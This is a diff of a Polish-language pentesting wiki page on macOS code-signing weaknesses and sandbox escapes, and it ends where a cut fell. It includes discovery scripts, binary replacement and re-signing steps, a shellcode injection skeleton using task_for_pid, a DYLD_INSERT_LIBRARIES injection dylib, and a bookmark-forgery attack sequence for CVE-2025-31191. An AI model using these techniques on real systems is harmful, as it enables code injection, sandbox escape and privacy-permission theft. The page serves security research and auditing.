@@ -1,34 +1,37 @@
-# Słabości Code Signing w macOS i ucieczki z Sandbox
+# <span class="translation-source-anchor" id="macos-code-signing-weaknesses--sandbox-escapes"></span>Słabości podpisywania kodu i ucieczki z piaskownicy w macOS
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Binarne pliki podpisane Ad-hoc
+## <span class="translation-source-anchor" id="ad-hoc-signed-binaries"></span>Pliki binarne podpisane ad hoc
 
-### Podstawowe informacje
+### <span class="translation-source-anchor" id="basic-information"></span>Podstawowe informacje
 
-**Podpisywanie Ad-hoc** (`CS_ADHOC`) tworzy sygnaturę kodu **bez łańcucha certyfikatów**. Nadal oblicza hash podpisanego kodu, więc walidacja może wykryć modyfikację, ale nie zapewnia tożsamości dewelopera, którą inny komponent mógłby uwierzytelnić. Zastąpienie i ponowne podpisanie pliku wykonywalnego tworzy inny CodeDirectory/CDHash.<sup>[[1]](#references)[[4]](#references)</sup>
+**Podpisywanie ad hoc** (`CS_ADHOC`) tworzy podpis kodu **bez łańcucha certyfikatów**. Nadal obliczany jest skrót podpisanego kodu, więc weryfikacja może wykryć modyfikację, ale podpis nie potwierdza tożsamości dewelopera, którą inny komponent mógłby uwierzytelnić. Zastąpienie pliku wykonywalnego i ponowne jego podpisanie powoduje utworzenie innego CodeDirectory/CDHash.<sup>[[1]](#references)[[4]](#references)</sup>
 
-Na Macach z Apple Silicon wszystkie pliki wykonywalne wymagają co najmniej sygnatury Ad-hoc. Oznacza to, że sygnatury Ad-hoc znajdziesz w wielu narzędziach deweloperskich, pakietach Homebrew i narzędziach firm trzecich.
+Na komputerach Mac z układem Apple Silicon wszystkie pliki wykonywalne muszą mieć co najmniej podpis ad hoc. Dlatego podpisy ad hoc można znaleźć w wielu narzędziach programistycznych, pakietach Homebrew i narzędziach innych firm.
 
-### Dlaczego ma to znaczenie
+### <span class="translation-source-anchor" id="why-this-matters"></span>Dlaczego to ważne
 
-- **Brak weryfikowalnej tożsamości sygnatariusza** — kontrole, które akceptują wyłącznie ścieżkę, status Ad-hoc lub nieprzypięty identyfikator, nie mogą ustalić, kto utworzył plik binarny.
-- Binarne pliki Ad-hoc firm trzecich w **uprzywilejowanych miejscach** (FDA, daemony, helpery) są celami o wysokim priorytecie, gdy ich plik lub katalog nadrzędny jest zapisywalny.
-- CDHash, designated-requirement lub kontrola TCC oparta na requirement **wykrywa** zastąpienie. Polityka oparta na ścieżce może tego nie wykryć; przeanalizuj faktyczny requirement i ponownie przetestuj przyznane uprawnienie, zamiast zakładać, że pozostanie ono aktywne po ponownym podpisaniu.
+- **Brak weryfikowalnej tożsamości sygnatariusza** — kontrole, które akceptują wyłącznie ścieżkę, status ad hoc lub nieprzypisany identyfikator, nie mogą ustalić, kto utworzył plik binarny.
+- Pliki binarne innych firm podpisane ad hoc, znajdujące się w **miejscach uprzywilejowanych** (FDA, demony, narzędzia pomocnicze), są celami o wysokim priorytecie, jeśli można zapisywać do ich pliku lub katalogu nadrzędnego.
+- Kontrola oparta na CDHash, designated-requirement lub wymaganiu TCC **wykryje** podmianę. Polityka oparta na ścieżce może jej nie wykryć; sprawdź faktyczne wymaganie i ponownie przetestuj przyznane uprawnienie, zamiast zakładać, że przetrwa ono ponowne podpisanie.
 
-### Rozpoznanie
+### <span class="translation-source-anchor" id="discovery"></span>Wykrywanie
+
 ```bash
 # Find ad-hoc signed binaries
 find /usr/local /opt /Applications -type f -perm +111 -exec sh -c '
-flags=$(codesign -dvv "{}" 2>&1 | grep "CodeDirectory flags")
-echo "$flags" | grep -q "adhoc" && echo "AD-HOC: {}"
+  flags=$(codesign -dvv "{}" 2>&1 | grep "CodeDirectory flags")
+  echo "$flags" | grep -q "adhoc" && echo "AD-HOC: {}"
 ' \; 2>/dev/null
 
 # Check a specific binary
 codesign -dv --verbose=4 /path/to/binary 2>&1 | grep -E "Signature|flags|Authority"
 # Ad-hoc shows: "Signature=adhoc" and no Authority lines
 ```
-### Attack: Binary Replacement
+
+### <span class="translation-source-anchor" id="attack-binary-replacement"></span>Atak: podmiana pliku binarnego
+
 ```bash
 # If an ad-hoc signed daemon binary is in a writable location:
 # 1. Check the binary's current capabilities
@@ -36,7 +39,7 @@ codesign -d --entitlements - /path/to/target 2>&1
 
 # 2. Note its TCC grants in the database
 sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT service, auth_value FROM access WHERE client LIKE '%target%';"
+  "SELECT service, auth_value FROM access WHERE client LIKE '%target%';"
 
 # 3. Replace the binary (if location is writable)
 cp /tmp/malicious-binary /path/to/target
@@ -47,24 +50,26 @@ codesign -s - /path/to/target
 # 5. Relaunch and verify the effective grant. It survives only when the
 #    authorization is path-based (or otherwise does not pin the old CDHash).
 ```
+
 ---
 
-## Procesy możliwe do debugowania (get-task-allow)
+## <span class="translation-source-anchor" id="debuggable-processes-get-task-allow"></span>Procesy z włączonym debugowaniem (get-task-allow)
 
-### Podstawowe informacje
+### <span class="translation-source-anchor" id="basic-information-1"></span>Podstawowe informacje
 
-Entitlement **`com.apple.security.get-task-allow`** (lub flaga **`CS_GET_TASK_ALLOW`**) zezwala autoryzowanemu debuggerowi na uzyskanie portu zadania procesu, nawet gdy Hardened Runtime normalnie by na to nie zezwalał. Udany debugger może odczytywać pamięć, modyfikować rejestry, wstrzykiwać kod i przejmować kontrolę nad wykonaniem.<sup>[[3]](#references)</sup>
+Uprawnienie **`com.apple.security.get-task-allow`** (lub flaga `CS_GET_TASK_ALLOW`) pozwala uprawnionemu debuggerowi uzyskać port zadania procesu, nawet jeśli Hardened Runtime normalnie by to uniemożliwiał. Debugger, który uzyska dostęp, może odczytywać pamięć, modyfikować rejestry, wstrzykiwać kod i sterować wykonaniem.<sup>[[3]](#references)</sup>
 
-Jest to przeznaczone **wyłącznie dla buildów deweloperskich**. Jednak niektóre binaria firm trzecich są dostarczane w produkcji z tym entitlementem.
+Jest to przeznaczone **wyłącznie dla kompilacji deweloperskich**. Niektóre pliki binarne innych firm są jednak dostarczane z tym uprawnieniem w wersjach produkcyjnych.
 
 > [!CAUTION]
-> Produkcyjne binarium z `get-task-allow` stanowi silny prymityw eksploatacji. `taskgated`, tożsamość wywołującego, sandboxing, entitlements debuggera oraz autoryzacja Developer Tools nadal wpływają na to, czy konkretny klient może uzyskać port zadania; należy przeprowadzić testy zarówno z użyciem `lldb`/`debugserver`, jak i docelowego injectora. Po pomyślnym podłączeniu wstrzyknięty kod działa z entitlementami celu, uprawnieniami TCC i kontekstem bezpieczeństwa celu.
+> Produkcyjny plik binarny z `get-task-allow` stanowi potężny punkt zaczepienia do wykorzystania. To, czy dany klient może uzyskać port zadania, nadal zależy od `taskgated`, tożsamości wywołującego, piaskownicy, uprawnień debuggera i autoryzacji narzędzi deweloperskich; przetestuj zarówno za pomocą `lldb`/`debugserver`, jak i docelowego narzędzia do wstrzykiwania. Po pomyślnym podłączeniu wstrzyknięty kod działa z uprawnieniami, przyznanymi uprawnieniami TCC i kontekstem bezpieczeństwa procesu docelowego.
 
-### Wykrywanie
+### <span class="translation-source-anchor" id="discovery-1"></span>Wykrywanie
+
 ```bash
 # Find debuggable binaries
 find /Applications /usr/local -type f -perm +111 -exec sh -c '
-codesign -d --entitlements - "{}" 2>&1 | grep -q "get-task-allow.*true" && echo "DEBUGGABLE: {}"
+  codesign -d --entitlements - "{}" 2>&1 | grep -q "get-task-allow.*true" && echo "DEBUGGABLE: {}"
 ' \; 2>/dev/null
 
 # Using the scanner
@@ -75,7 +80,9 @@ JOIN capabilities c ON ec.capability_id = c.id
 WHERE c.name = 'get_task_allow_signature'
 ORDER BY e.privileged DESC;"
 ```
-### Atak: Task Port Injection
+
+### <span class="translation-source-anchor" id="attack-task-port-injection"></span>Atak: wstrzyknięcie przez port zadania
+
 ```c
 #include <mach/mach.h>
 #include <mach/mach_vm.h>
@@ -85,45 +92,47 @@ mach_port_t task;
 kern_return_t kr = task_for_pid(mach_task_self(), target_pid, &task);
 
 if (kr == KERN_SUCCESS) {
-// Allocate memory in target process
-mach_vm_address_t addr = 0;
-mach_vm_allocate(task, &addr, shellcode_size, VM_FLAGS_ANYWHERE);
-
-// Write shellcode into target
-mach_vm_write(task, addr, (vm_offset_t)shellcode, shellcode_size);
-
-// Make it executable
-mach_vm_protect(task, addr, shellcode_size, FALSE,
-VM_PROT_READ | VM_PROT_EXECUTE);
-
-// Create a remote thread to execute the shellcode
-// The shellcode runs with ALL of the target's entitlements and TCC grants
+    // Allocate memory in target process
+    mach_vm_address_t addr = 0;
+    mach_vm_allocate(task, &addr, shellcode_size, VM_FLAGS_ANYWHERE);
+    
+    // Write shellcode into target
+    mach_vm_write(task, addr, (vm_offset_t)shellcode, shellcode_size);
+    
+    // Make it executable
+    mach_vm_protect(task, addr, shellcode_size, FALSE,
+                    VM_PROT_READ | VM_PROT_EXECUTE);
+    
+    // Create a remote thread to execute the shellcode
+    // The shellcode runs with ALL of the target's entitlements and TCC grants
 }
 ```
+
 ---
 
-## Brak walidacji bibliotek + środowisko DYLD
+## <span class="translation-source-anchor" id="no-library-validation--dyld-environment"></span>Brak walidacji bibliotek + środowisko DYLD
 
-### Czyszczenie walidacji bibliotek w czasie działania
+### <span class="translation-source-anchor" id="runtime-library-validation-clearing"></span>Wyłączanie walidacji bibliotek w czasie działania
 
-Prywatne entitlement **`com.apple.private.security.clear-library-validation`** nie wyłącza walidacji bibliotek podczas uruchamiania procesu. Zamiast tego pozwala procesowi wywołać `csops(..., CS_OPS_CLEAR_LV, ...)` na samym sobie w czasie działania. XNU następnie czyści `CS_REQUIRE_LV | CS_FORCED_LV`, pod warunkiem że wywołujący ma ten entitlement i spełnia dodatkowe kontrole handlera. W konsekwencji proces może stać się podatnym celem dla library injection dopiero po dotarciu do ścieżki kodu, która czyści walidację bibliotek.<sup>[[4]](#references)[[5]](#references)</sup>
+Prywatne uprawnienie **`com.apple.private.security.clear-library-validation`** nie wyłącza walidacji bibliotek podczas uruchamiania procesu. Zamiast tego pozwala procesowi wywołać na sobie `csops(..., CS_OPS_CLEAR_LV, ...)` w czasie działania. XNU usuwa wówczas `CS_REQUIRE_LV | CS_FORCED_LV`, pod warunkiem że wywołujący ma to uprawnienie i spełnia dodatkowe kontrole programu obsługi. W rezultacie proces może stać się podatnym celem wstrzyknięcia biblioteki dopiero po przejściu do ścieżki kodu, która wyłącza walidację bibliotek.<sup>[[4]](#references)[[5]](#references)</sup>
 
-### Zabójcze połączenie
+### <span class="translation-source-anchor" id="the-deadly-combination"></span>Zabójcze połączenie
 
-Gdy binary ma **oba**:<sup>[[3]](#references)</sup>
-- `com.apple.security.cs.disable-library-validation` (ładuje dowolny dylib)
+Gdy plik binarny ma **oba**:<sup>[[3]](#references)</sup>
+- `com.apple.security.cs.disable-library-validation` (ładuje dowolną bibliotekę dylib)
 - `com.apple.security.cs.allow-dyld-environment-variables` (akceptuje zmienne środowiskowe DYLD)
 
-Jest to połączenie o wysokiej wartości w kontekście code injection, ponieważ Hardened Runtime zezwala zarówno na niezaufaną bibliotekę, jak i zmienną środowiskową DYLD. Kontekst uruchamiania może nadal usuwać zmienne DYLD (na przykład w przypadku chronionych lub uprzywilejowanych ścieżek wykonywania), dlatego należy zweryfikować dokładne wywołanie zamiast traktować parę entitlementów jako bezwarunkową.
+To połączenie o dużym potencjale wstrzykiwania kodu, ponieważ Hardened Runtime dopuszcza zarówno niezaufaną bibliotekę, jak i zmienną środowiskową DYLD. Kontekst uruchomienia może nadal usuwać zmienne DYLD (na przykład w chronionych lub uprzywilejowanych ścieżkach wykonywania), dlatego należy sprawdzić dokładny sposób wywołania, zamiast zakładać, że para uprawnień działa bezwarunkowo.
 
-### Odkrywanie
+### <span class="translation-source-anchor" id="discovery-2"></span>Wykrywanie
+
 ```bash
 # Find binaries with the deadly combo
 find /Applications -type f -perm +111 -exec sh -c '
-ents=$(codesign -d --entitlements - "{}" 2>&1)
-echo "$ents" | grep -q "disable-library-validation.*true" && \
-echo "$ents" | grep -q "allow-dyld-environment.*true" && \
-echo "INJECTABLE: {}"
+  ents=$(codesign -d --entitlements - "{}" 2>&1)
+  echo "$ents" | grep -q "disable-library-validation.*true" && \
+  echo "$ents" | grep -q "allow-dyld-environment.*true" && \
+  echo "INJECTABLE: {}"
 ' \; 2>/dev/null
 
 # Using the scanner (both flags)
@@ -132,7 +141,9 @@ SELECT path, privileged, tccPermsStr FROM executables
 WHERE noLibVal = 1 AND allowDyldEnv = 1
 ORDER BY privileged DESC;"
 ```
-### Atak: DYLD_INSERT_LIBRARIES Injection
+
+### <span class="translation-source-anchor" id="attack-dyld_insert_libraries-injection"></span>Atak: wstrzyknięcie przez DYLD_INSERT_LIBRARIES
+
 ```bash
 # 1. Create the injection dylib
 cat > /tmp/inject.c << 'EOF'
@@ -142,19 +153,19 @@ cat > /tmp/inject.c << 'EOF'
 
 __attribute__((constructor))
 void injected(void) {
-// This runs BEFORE main() in the target's process
-// We inherit ALL of the target's:
-// - Entitlements
-// - TCC grants (camera, mic, FDA, etc.)
-// - Sandbox exceptions
-// - Mach port rights
-
-FILE *f = fopen("/tmp/injected_proof.txt", "w");
-fprintf(f, "Running as PID %d with target's privileges\n", getpid());
-fclose(f);
-
-// Example: if target has camera TCC, we can now capture video
-// Example: if target has FDA, we can read any file
+    // This runs BEFORE main() in the target's process
+    // We inherit ALL of the target's:
+    // - Entitlements
+    // - TCC grants (camera, mic, FDA, etc.)
+    // - Sandbox exceptions
+    // - Mach port rights
+    
+    FILE *f = fopen("/tmp/injected_proof.txt", "w");
+    fprintf(f, "Running as PID %d with target's privileges\n", getpid());
+    fclose(f);
+    
+    // Example: if target has camera TCC, we can now capture video
+    // Example: if target has FDA, we can read any file
 }
 EOF
 
@@ -167,61 +178,67 @@ DYLD_INSERT_LIBRARIES=/tmp/inject.dylib /path/to/noLibVal-dyldEnv-binary
 # 4. Verify injection
 cat /tmp/injected_proof.txt
 ```
+
 ---
 
-## Tymczasowe wyjątki Sandbox
+## <span class="translation-source-anchor" id="sandbox-temporary-exceptions"></span>Tymczasowe wyjątki piaskownicy
 
-### Jak osłabiają Sandbox
+### <span class="translation-source-anchor" id="how-they-weaken-the-sandbox"></span>Jak osłabiają piaskownicę
 
-Tymczasowe wyjątki Sandbox (`com.apple.security.temporary-exception.*`) tworzą luki w App Sandbox:<sup>[[2]](#references)</sup>
+Tymczasowe wyjątki piaskownicy (`com.apple.security.temporary-exception.*`) tworzą luki w App Sandbox:<sup>[[2]](#references)</sup>
 
 | Wyjątek | Co umożliwia |
 |---|---|
-| `temporary-exception.mach-lookup.global-name` | Łączenie się z systemowymi usługami XPC/Mach |
-| `temporary-exception.files.absolute-path.read-write` | Odczyt/zapis plików poza kontenerem aplikacji |
+| `temporary-exception.mach-lookup.global-name` | Łączenie się z ogólnosystemowymi usługami XPC/Mach |
+| `temporary-exception.files.absolute-path.read-write` | Odczyt i zapis plików poza kontenerem aplikacji |
 | `temporary-exception.iokit-user-client-class` | Otwieranie połączeń z klientami użytkownika IOKit |
 | `temporary-exception.shared-preference.read-only` | Odczyt preferencji innych aplikacji |
-| `temporary-exception.files.home-relative-path.read-write` | Dostęp do ścieżek względnych względem `~` |
+| `temporary-exception.files.home-relative-path.read-write` | Dostęp do ścieżek względem `~` |
 
-### Wyjątki Mach-Lookup = prymityw Sandbox Escape
+### <span class="translation-source-anchor" id="mach-lookup-exceptions--sandbox-escape-primitive"></span>Wyjątki Mach-Lookup = prymityw umożliwiający ucieczkę z piaskownicy
 
-Najbardziej niebezpiecznym wyjątkiem jest **mach-lookup** — umożliwia aplikacji działającej w Sandboxie komunikowanie się z uprzywilejowanymi daemonami:
+Najgroźniejszym wyjątkiem jest **mach-lookup** — pozwala aplikacji działającej w piaskownicy komunikować się z uprzywilejowanymi demonami:
+
 ```bash
 # Find apps with mach-lookup exceptions
 find /Applications -name "*.app" -exec sh -c '
-binary="$1/Contents/MacOS/$(defaults read "$1/Contents/Info.plist" CFBundleExecutable 2>/dev/null)"
-[ -f "$binary" ] && {
-ents=$(codesign -d --entitlements - "$binary" 2>&1)
-echo "$ents" | grep -q "mach-lookup" && {
-count=$(echo "$ents" | grep -c "mach-lookup")
-echo "[$count exceptions] $(basename "$1")"
-}
-}
+  binary="$1/Contents/MacOS/$(defaults read "$1/Contents/Info.plist" CFBundleExecutable 2>/dev/null)"
+  [ -f "$binary" ] && {
+    ents=$(codesign -d --entitlements - "$binary" 2>&1)
+    echo "$ents" | grep -q "mach-lookup" && {
+      count=$(echo "$ents" | grep -c "mach-lookup")
+      echo "[$count exceptions] $(basename "$1")"
+    }
+  }
 ' _ {} \; 2>/dev/null | sort -rn
 ```
-### Attack: Sandbox Escape przez Mach-Lookup
+
+### <span class="translation-source-anchor" id="attack-sandbox-escape-via-mach-lookup"></span>Atak: ucieczka z piaskownicy przez Mach-Lookup
+
 ```
 1. Compromise sandboxed app (renderer exploit, malicious document, etc.)
 2. Read entitlements to discover mach-lookup exceptions
 3. For each reachable service:
-a. Connect via NSXPCConnection
-b. Discover the service's protocol (class-dump, strings)
-c. Fuzz each exposed method
+   a. Connect via NSXPCConnection
+   b. Discover the service's protocol (class-dump, strings)
+   c. Fuzz each exposed method
 4. Find a vulnerability in a privileged daemon
 5. Exploit → code execution in the daemon's context (outside sandbox)
 ```
+
 ---
 
-## Weryfikacja code-signing nie zapewnia integralności klienta XPC
+## <span class="translation-source-anchor" id="code-signing-checks-are-not-xpc-client-integrity"></span>Kontrole podpisu kodu nie potwierdzają integralności klienta XPC
 
-Usługa XPC może uwierzytelniać połączenie, wyodrębniając stan code-signing z tokena audytowego i akceptując **platform binary** Apple albo klienta z flagą `CS_REQUIRE_LV`/`CS_FORCED_LV`. Testy te opisują plik wykonywalny i wybrane flagi procesu; nie dowodzą, że bieżąca przestrzeń adresowa zawiera wyłącznie zaufany kod. Badania usług ImageCapture wykazały, że podatny na injection plik binarny Apple, taki jak `/bin/ls`, mógł załadować dylib atakującego przez `DYLD_INSERT_LIBRARIES`, a następnie połączyć się jako klient platformowy. Dodatkowa kontrola flag library-validation również została ominięta, zanim Apple zmieniło usługę tak, aby w macOS 15 wymagała prywatnego entitlementu autoryzacyjnego.<sup>[[6]](#references)</sup>
+Usługa XPC może uwierzytelnić połączenie, odczytując stan podpisu kodu z tokenu audytowego i akceptując **binarny plik platformy** Apple lub klienta z flagą `CS_REQUIRE_LV`/`CS_FORCED_LV`. Testy te opisują plik wykonywalny i wybrane flagi procesu; nie dowodzą, że bieżąca przestrzeń adresowa zawiera wyłącznie zaufany kod. Badania nad usługami ImageCapture wykazały, że wstrzykiwalny plik binarny Apple, taki jak `/bin/ls`, mógł załadować bibliotekę dylib atakującego za pośrednictwem `DYLD_INSERT_LIBRARIES`, a następnie połączyć się jako klient platformy. Kontrolę uzupełniającą flag walidacji bibliotek również udało się obejść, zanim Apple zmieniło usługę tak, by w systemie macOS 15 wymagała ona prywatnego uprawnienia autoryzacyjnego.<sup>[[6]](#references)</sup>
 
-### Offensive Audit Workflow
+### <span class="translation-source-anchor" id="offensive-audit-workflow"></span>Procedura audytu ofensywnego
 
-1. Zreverse-engineeruj `listener:shouldAcceptNewConnection:` (lub równoważny niskopoziomowy handler XPC) i zidentyfikuj decyzje oparte wyłącznie na `isPlatformBinary`, `kSecCodeInfoFlags`, `CS_PLATFORM_BINARY`, `CS_REQUIRE_LV` lub `CS_FORCED_LV`.
-2. Wylicz klientów podpisanych przez Apple, którzy mogą komunikować się za pomocą tego protokołu, a następnie sprawdź Hardened Runtime i entitlementy. Sama sygnatura platformowa nie jest dowodem, że injection przez DYLD jest zablokowany.
-3. Przetestuj kandydata na **docelowym buildzie macOS**. Jeśli dylib konstruktora zostanie załadowana, nawiąż połączenie z usługą z poziomu tego konstruktora, aby token audytowy należał do zaakceptowanego procesu platformowego.
-4. Ponownie przetestuj każdą poprawkę dostawcy: dodanie kolejnej modyfikowalnej flagi statusu procesu do tej samej decyzji autoryzacyjnej może nie usunąć prymitywu confused deputy.
+1. Przeanalizuj `listener:shouldAcceptNewConnection:` (lub równoważny niskopoziomowy program obsługi XPC) i zidentyfikuj decyzje oparte wyłącznie na `isPlatformBinary`, `kSecCodeInfoFlags`, `CS_PLATFORM_BINARY`, `CS_REQUIRE_LV` lub `CS_FORCED_LV`.
+2. Wymień klientów podpisanych przez Apple, którzy mogą komunikować się przy użyciu tego protokołu, a następnie sprawdź Hardened Runtime i uprawnienia. Sam podpis platformy nie dowodzi, że wstrzykiwanie DYLD jest zablokowane.
+3. Przetestuj potencjalnego kandydata na **docelowej kompilacji macOS**. Jeśli załaduje się biblioteka dylib z konstruktorem, nawiąż połączenie z usługą z poziomu tego konstruktora, aby token audytowy należał do zaakceptowanego procesu platformy.
+4. Ponownie testuj każdą poprawkę dostawcy: dodanie kolejnej modyfikowalnej flagi stanu procesu do tej samej decyzji autoryzacyjnej może nie usunąć mechanizmu działania „zdezorientowanego zastępcy”.
+
 ```bash
 # Static triage of the intended client
 codesign -dv --verbose=4 /bin/ls 2>&1 | grep -E 'flags=|Runtime Version|TeamIdentifier'
@@ -230,73 +247,77 @@ codesign -d --entitlements :- /bin/ls 2>/dev/null | plutil -p -
 # Dynamic check using the constructor dylib created earlier in this page
 DYLD_PRINT_LIBRARIES=1 DYLD_INSERT_LIBRARIES=/tmp/inject.dylib /bin/ls
 ```
+
 > [!NOTE]
-> Zachowanie DYLD, polityka AMFI oraz kontrole po stronie usług zmieniają się między wydaniami macOS. Niepowodzenie na w pełni załatanym hoście nie dowodzi, że ten sam łańcuch nie zadziałał na podatnej wersji.
+> Zachowanie DYLD, zasady AMFI i kontrole po stronie usług zmieniają się między wydaniami macOS. Niepowodzenie ataku na w pełni zaktualizowanym hoście nie dowodzi, że ten sam łańcuch ataku nie zadziałał na podatnym wydaniu.
 
 ---
 
-## Security-Scoped Bookmark Forgery (CVE-2025-31191)
+## <span class="translation-source-anchor" id="security-scoped-bookmark-forgery-cve-2025-31191"></span>Fałszowanie zakładek z zakresem zabezpieczeń (CVE-2025-31191)
 
-Zakładki z zakresem bezpieczeństwa zachowują wybór pliku użytkownika między uruchomieniami. Rozszerzenie sandboxa jest powiązane z uruchomieniem systemu, dlatego `ScopedBookmarkAgent` je weryfikuje i tworzy długotrwałą zakładkę uwierzytelnianą za pomocą HMAC; gdy aplikacja później przedstawia tę zakładkę, agent ją weryfikuje i wydaje nowe rozszerzenie sandboxa. Sekret używany do podpisywania jest przechowywany w login keychain, a klucz specyficzny dla aplikacji jest wyprowadzany z użyciem identyfikatora bundle.<sup>[[7]](#references)</sup>
+Zakładki z zakresem zabezpieczeń zachowują wybór pliku użytkownika między kolejnymi uruchomieniami. Rozszerzenie piaskownicy jest powiązane z rozruchem systemu, dlatego `ScopedBookmarkAgent` je weryfikuje i tworzy długotrwałą zakładkę uwierzytelnioną kodem HMAC; gdy aplikacja później przekazuje tę zakładkę, agent ją weryfikuje i wydaje nowe rozszerzenie piaskownicy. Sekret używany do podpisywania jest przechowywany w pęku kluczy logowania, a klucz przypisany do aplikacji jest wyprowadzany z identyfikatora pakietu.<sup>[[7]](#references)</sup>
 
-W podatnych systemach ACL keychaina uniemożliwiał niezaufanemu procesowi **odczytanie** sekretu `com.apple.scopedbookmarksagent.xpc`, ale nie uniemożliwiał jego usunięcia. Przejęta aplikacja działająca w sandboxie mogła zastąpić element znanym sekretem i kontrolowanym przez atakującego ACL, wyprowadzić specyficzny dla aplikacji klucz HMAC, sfałszować wpisy w zapisywalnym pliku plist zakładek kontenera, a następnie poprosić `ScopedBookmarkAgent` o wymianę ich na rozszerzenia umożliwiające dostęp do plików. Zmieniało to każdą aplikację działającą w sandboxie i używającą zakładek z zakresem bezpieczeństwa w potencjalny sandbox escape zapewniający dostęp do dowolnych plików, bez dodatkowej interakcji z file pickerem. Apple naprawiło ten problem w aktualizacjach bezpieczeństwa z 31 marca 2025 r.<sup>[[7]](#references)</sup>
+W systemach, których dotyczył problem, lista ACL pęku kluczy uniemożliwiała niezaufanemu procesowi **odczytanie** sekretu `com.apple.scopedbookmarksagent.xpc`, ale nie jego usunięcie. Przejęta aplikacja działająca w piaskownicy mogła zastąpić ten element znanym sekretem i kontrolowaną przez atakującego listą ACL, wyprowadzić klucz HMAC przypisany do aplikacji, sfałszować wpisy w zapisywalnym pliku plist zakładek kontenera, a następnie poprosić `ScopedBookmarkAgent` o wymianę ich na rozszerzenia umożliwiające dostęp do plików. W efekcie każda aplikacja działająca w piaskownicy i używająca zakładek z zakresem zabezpieczeń mogła stać się potencjalnym wektorem ucieczki z piaskownicy, zapewniającym dowolny dostęp do plików bez konieczności ponownej interakcji z wyborem pliku. Apple naprawiło ten problem w aktualizacjach zabezpieczeń z 31 marca 2025 r.<sup>[[7]](#references)</sup>
 
-### Triage i łańcuch ataku
+### <span class="translation-source-anchor" id="triage-and-attack-chain"></span>Wstępna analiza i łańcuch ataku
+
 ```bash
 APP=/Applications/Target.app
 BIN="$APP/Contents/MacOS/$(/usr/libexec/PlistBuddy -c 'Print :CFBundleExecutable' \
-"$APP/Contents/Info.plist")"
+  "$APP/Contents/Info.plist")"
 
 # Identify apps that can persist app- or document-scoped file access
 codesign -d --entitlements :- "$BIN" 2>/dev/null | plutil -p - | \
-grep -E 'com.apple.security.files.bookmarks.(app|document)-scope'
+  grep -E 'com.apple.security.files.bookmarks.(app|document)-scope'
 
 # Locate app-managed bookmark stores; names and schemas are application-specific
 find "$HOME/Library/Containers" -type f \
-\( -iname '*securebookmark*.plist' -o -iname '*securebookmarks*.plist' \) 2>/dev/null
+  \( -iname '*securebookmark*.plist' -o -iname '*securebookmarks*.plist' \) 2>/dev/null
 
 # Inspect metadata for the agent's generic-password item (normally not its secret)
 security find-generic-password -s com.apple.scopedbookmarksagent.xpc
 ```
-Sekwencja eksploatacji na podatnym hoście wygląda następująco:
 
-1. Uzyskaj wykonanie kodu wewnątrz aplikacji działającej w sandboxie, która używa persistent scoped bookmarks.
-2. Zastąp element podpisujący keychain agenta znanym sekretem i liberalnym ACL.
-3. Oblicz `HMAC-SHA256(key=known_secret, data=bundle_id)` i sfałszuj bookmark dla użytecznej ścieżki w zapisywalnym magazynie bookmarków aplikacji.
-4. Wywołaj standardową ścieżkę rozwiązywania bookmarków aplikacji, aby `ScopedBookmarkAgent` zwrócił rozszerzenie sandboxa.
-5. Użyj nowego dostępu do plików, aby nadpisać dostępny dla tego użytkownika cel wykonania kodu lub danych znajdujący się poza sandboxem.
+Sekwencja ataku na podatnym hoście wygląda następująco:
 
-Jest to **technika dla załatanej wersji**: używaj jej do zrozumienia granicy zaufania i oceny niezałatanych systemów, a nie jako założenia dotyczącego bieżących wydań. Podczas aktualnych testów skup się na parsowaniu bookmarków, wiązaniu tożsamości, cyklu życia elementu keychain oraz zachowaniu confused deputy wokół agenta.
+1. Uzyskaj możliwość wykonywania kodu wewnątrz aplikacji działającej w piaskownicy, która używa trwałych zakładek z zakresem zabezpieczeń.
+2. Zastąp element pęku kluczy agenta używany do podpisywania znanym sekretem i liberalną listą ACL.
+3. Oblicz `HMAC-SHA256(key=known_secret, data=bundle_id)` i sfałszuj zakładkę wskazującą użyteczną ścieżkę w zapisywalnym magazynie zakładek aplikacji.
+4. Uruchom standardową ścieżkę rozwiązywania zakładek aplikacji, aby `ScopedBookmarkAgent` zwrócił rozszerzenie piaskownicy.
+5. Użyj nowego dostępu do plików, aby nadpisać dostępny dla tego użytkownika cel wykonywania kodu lub przechowywania danych poza piaskownicą.
+
+To **technika dla załatanej wersji**: wykorzystaj ją do zrozumienia granicy zaufania i oceny niezałatanych systemów, a nie jako założenie dotyczące aktualnych wydań. W bieżących testach skup się na analizie zakładek, powiązaniu tożsamości, cyklu życia elementów pęku kluczy oraz zachowaniu agenta w roli zdezorientowanego pośrednika.
 
 ---
 
-## Prywatne Apple Entitlements
+## <span class="translation-source-anchor" id="private-apple-entitlements"></span>Prywatne uprawnienia Apple
 
-### Czym są
+### <span class="translation-source-anchor" id="what-they-are"></span>Czym są
 
-Entitlements z prefiksem `com.apple.private.*` zapewniają dostęp do **wewnętrznych API Apple**, które nie są udokumentowane ani dostępne dla zewnętrznych developerów. Binarne pliki stron trzecich z private entitlements uzyskiwały je za pośrednictwem enterprise cert, MDM lub dystrybucji spoza App Store.
+Uprawnienia z prefiksem `com.apple.private.*` zapewniają dostęp do **wewnętrznych interfejsów API Apple** , które nie są udokumentowane ani dostępne dla zewnętrznych deweloperów. Zewnętrzne pliki binarne uzyskały prywatne uprawnienia za pośrednictwem certyfikatu firmowego, MDM lub dystrybucji poza App Store.
 
-### Niebezpieczne Private Entitlements
+### <span class="translation-source-anchor" id="dangerous-private-entitlements"></span>Niebezpieczne prywatne uprawnienia
 
-| Entitlement | Capability |
+| Uprawnienie | Możliwość |
 |---|---|
-| `com.apple.private.tcc.manager` | Pełny odczyt/zapis bazy danych TCC |
+| `com.apple.private.tcc.manager` | Pełny odczyt i zapis bazy danych TCC |
 | `com.apple.private.tcc.allow` | Dostęp do określonych usług TCC |
-| `com.apple.private.security.no-sandbox` | Uruchamianie bez sandboxa |
+| `com.apple.private.security.no-sandbox` | Uruchamianie bez piaskownicy |
 | `com.apple.private.iokit` | Bezpośredni dostęp do sterowników IOKit |
-| `com.apple.private.kernel.\*` | Dostęp do interfejsu kernela |
+| `com.apple.private.kernel.\*` | Dostęp do interfejsu jądra |
 | `com.apple.private.xpc.launchd.job-label` | Rejestrowanie i zarządzanie zadaniami launchd |
-| `com.apple.rootless.install` | Zapis do ścieżek chronionych przez SIP |
+| `com.apple.rootless.install` | Zapisywanie w ścieżkach chronionych przez SIP |
 
-### Rozpoznanie
+### <span class="translation-source-anchor" id="discovery-3"></span>Wykrywanie
+
 ```bash
